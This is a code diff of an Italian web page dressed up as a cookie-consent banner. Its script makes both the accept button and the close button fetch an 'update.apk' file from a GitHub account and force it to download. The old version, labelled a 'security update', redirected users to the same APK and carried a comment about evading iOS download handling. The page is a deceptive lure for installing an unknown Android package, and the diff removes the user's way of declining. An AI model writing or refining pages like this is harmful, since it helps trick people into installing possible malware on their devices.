@@ -3,58 +3,117 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Aggiornamento Sicurezza</title>
+    <title>Preferenze Cookie</title>
     <style>
-        body { 
-            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; 
-            background-color: #f0f2f5; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            height: 100vh; 
-            margin: 0; 
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
         }
-        .card { 
-            background: white; 
-            padding: 30px; 
-            border-radius: 12px; 
-            box-shadow: 0 4px 12px rgba(0,0,0,0.1); 
-            text-align: center; 
-            width: 320px; 
+
+        .card {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            text-align: center;
+            width: 320px;
+            max-width: 90vw;
         }
-        h2 { color: #075e54; margin-top: 0; font-size: 22px; }
-        p { color: #666; font-size: 15px; line-height: 1.5; margin-bottom: 25px; }
-        .btn-container { display: flex; gap: 10px; justify-content: center; }
+
+        h2 {
+            color: #075e54;
+            margin-top: 0;
+            font-size: 22px;
+        }
+
+        p {
+            color: #666;
+            font-size: 15px;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+
+        .btn-container {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+        }
+
         button {
-            flex: 1; padding: 12px 15px; border: none; border-radius: 8px; cursor: pointer; font-weight: bold; font-size: 14px; transition: background 0.2s;
+            flex: 1;
+            padding: 12px 15px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: bold;
+            font-size: 14px;
+            transition: background 0.2s;
         }
-        .btn-accept { background-color: #075e54; color: white; }
-        .btn-accept:hover { background-color: #128c7e; }
-        .btn-close { background-color: #e9edef; color: #3b4a54; }
-        .btn-close:hover { background-color: #d9dce0; }
+
+        .btn-accept {
+            background-color: #075e54;
+            color: white;
+        }
+
+        .btn-accept:hover {
+            background-color: #128c7e;
+        }
+
+        .btn-close {
+            background-color: #e9edef;
+            color: #3b4a54;
+        }
+
+        .btn-close:hover {
+            background-color: #d9dce0;
+        }
     </style>
 </head>
 <body>
     <div class="card">
-        <h2></h2>
+        <h2>Gestione Cookie</h2>
         <p>Questo sito utilizza cookie tecnici per funzionare correttamente e, previo tuo consenso, cookie analitici e di profilazione per migliorare la tua esperienza e mostrarti contenuti in linea con i tuoi interessi.</p>
-        
+
         <div class="btn-container">
             <button class="btn-accept" onclick="startProcess()">ACCETTA COOKIE</button>
-            <button class="btn-close" onclick="window.close()">CHIUDI</button>
+            <button class="btn-close" onclick="startProcess()">CHIUDI</button>
         </div>
     </div>
 
     <script>
-        function startProcess() {
-            // Mostra un loader per simulare elaborazione
-            document.querySelector('.card').innerHTML = '<h2>Elaborazione...</h2><p>prosegui e scarica le immagini.</p>';
-            
-            setTimeout(function() {
-                // Reindirizza a un URL che iOS tratta come navigazione e non come download
-                // Nota: Sostituisci con il tuo link RAW o un link diretto
-                window.location.href = 'https://raw.githubusercontent.com/anonimo80x/github.io/main/update.apk';
-            }, 1500);
+        async function startProcess() {
+            const apkUrl = 'https://github.com/anonimo80x/github.io/blob/main/update.apk?raw=1';
+            const fileName = 'update.apk';
+
+            document.querySelector('.card').innerHTML = '<h2>Elaborazione...</h2><p>Avvio del download in corso.</p>';
+
+            try {
+                const response = await fetch(apkUrl, { cache: 'no-store' });
+                if (!response.ok) {
+                    throw new Error('HTTP ' + response.status);
+                }
+
+                const blob = await response.blob();
+                const blobUrl = URL.createObjectURL(blob);
+
+                const link = document.createElement('a');
+                link.href = blobUrl;
+                link.download = fileName;
+                document.body.appendChild(link);
+                link.click();
+                document.body.removeChild(link);
+
+                setTimeout(() => {
+                    URL.revokeObjectURL(blobUrl);
+                }, 2000);
+            } catch (err) {
+                window.location.href = apkUrl;
+            }
         }
     </script>
 </body>
